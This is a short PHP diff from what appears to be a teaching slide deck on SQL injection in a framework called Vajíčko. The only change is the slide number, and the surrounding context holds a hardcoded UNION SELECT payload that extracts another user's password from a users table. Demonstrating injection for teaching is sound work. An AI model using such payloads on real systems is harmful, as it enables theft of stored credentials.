@@ -10,7 +10,7 @@
 /** @var array|null $foundUsers */
 
 $title = 'SQL injection vo FW Vajíčko';
-$slide = '13';
+$slide = '51';
 require __DIR__ . '/../_Partials/header.php';
 
 $payload = "xxx' UNION SELECT id, login, (SELECT password FROM users WHERE login='fero') AS password FROM users WHERE login='peter";
